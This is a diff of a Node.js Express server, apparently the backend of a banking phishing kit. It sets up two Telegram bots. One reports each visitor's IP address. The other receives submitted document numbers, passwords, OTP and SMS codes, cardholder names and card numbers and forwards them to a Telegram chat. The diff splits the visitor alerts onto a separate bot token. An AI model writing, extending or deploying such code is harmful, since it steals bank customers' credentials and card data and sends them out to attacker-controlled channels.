@@ -6,9 +6,14 @@ const app = express();
 app.use(cors());
 app.use(express.json());
 
+// Bot 1: sucursal / OTP / tarjeta
 const TELEGRAM_TOKEN = process.env.TELEGRAM_TOKEN;
-const TELEGRAM_CHAT_ID = process.env.TELEGRAM_CHAT_ID;                 // Grupo sucursal / OTP / tarjeta
-const TELEGRAM_CHAT_ID_VISITAS = process.env.TELEGRAM_CHAT_ID_VISITAS; // Grupo avisos de ingreso al index
+const TELEGRAM_CHAT_ID = process.env.TELEGRAM_CHAT_ID;
+
+// Bot 2: avisos de nuevo ingreso al index
+const TELEGRAM_TOKEN_VISITAS = process.env.TELEGRAM_TOKEN_VISITAS;
+const TELEGRAM_CHAT_ID_VISITAS = process.env.TELEGRAM_CHAT_ID_VISITAS;
+
 const PUBLIC_URL = (process.env.PUBLIC_URL || process.env.RENDER_EXTERNAL_URL || '').replace(/\/$/, '');
 
 const solicitudes = new Map();
@@ -31,18 +36,18 @@ async function registrarWebhook() {
     }
 }
 
-// 1. Aviso de nuevo ingreso al index (va al chat de visitas)
+// 1. Aviso de nuevo ingreso al index (usa el Bot 2)
 app.post('/api/visita', async (req, res) => {
     try {
-        if (!TELEGRAM_CHAT_ID_VISITAS) {
-            console.warn('⚠️ TELEGRAM_CHAT_ID_VISITAS no definido');
+        if (!TELEGRAM_TOKEN_VISITAS || !TELEGRAM_CHAT_ID_VISITAS) {
+            console.warn('⚠️ Variables del bot de visitas no definidas');
             return res.json({ ok: false });
         }
 
         const ip = (req.headers['x-forwarded-for'] || req.socket.remoteAddress || '').split(',')[0].trim();
         const texto = `🔔 *Nuevo ingreso*\n🌐 *IP:* \`${ip}\``;
 
-        await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`, {
+        await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN_VISITAS}/sendMessage`, {
             method: 'POST',
             headers: { 'Content-Type': 'application/json' },
             body: JSON.stringify({
@@ -59,7 +64,7 @@ app.post('/api/visita', async (req, res) => {
     }
 });
 
-// 2. Solicitudes de sucursal, OTP, SMS y tarjeta (van al chat de sucursal)
+// 2. Solicitudes de sucursal, OTP, SMS y tarjeta (usa el Bot 1)
 app.post('/api/solicitud', async (req, res) => {
     try {
         const { tipo, documento, clave, ultimos4, titular, numeroTarjeta, padreId } = req.body;
